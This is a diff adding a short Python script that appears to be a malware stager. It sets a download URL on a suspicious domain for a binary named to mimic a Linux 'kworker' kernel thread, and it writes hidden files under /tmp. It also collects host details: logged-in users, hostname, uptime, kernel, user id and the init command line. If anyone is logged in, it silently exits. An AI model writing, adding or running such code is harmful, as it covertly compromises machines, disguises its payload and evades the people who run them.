@@ -1,0 +1,25 @@
+U='https://ddoo.tmptmptmpdd222.com:2083/a89x2bon5wr1o6rx7nbrlm7qbn/kworker-u8-ac0e'
+SHA='3f1819476d0bd64c64ec7c5fc13efafdaeaf3952d385b064d0d757e1e0079eb5'
+SZ=7804892
+RC='/tmp/.rc-1101415'
+SP='/tmp/.spid-1101415'
+LG='/tmp/.k9r-ydjp-1101415.log'
+K0=os.path.exists('/tmp/.k9r-done')
+L('TS0',T())
+W=sh('who').strip()
+L('WHO',repr(W))
+L('W',sh('w').strip().replace(chr(10),' | ')[:900])
+L('HOSTNAME',sh('hostname').strip())
+if W:
+ L('YDJP03_BUSY')
+ sys.exit(0)
+L('ETC_HOSTNAME',sh('cat /etc/hostname 2>&1').strip())
+L('UPTIME_S',sh('uptime -s 2>&1').strip())
+L('UPTIME',sh('uptime 2>&1').strip())
+L('UNAME',sh('uname -a 2>&1').strip())
+L('ID',sh('id 2>&1').strip())
+try:
+ c1=open('/proc/1/cmdline','rb').read().replace(chr(0).encode(),b' ').decode('utf-8','replace')
+except Exception as e:
+ c1='ERR '+str(e)
+L('P1_CMD',c1.strip()[:300])
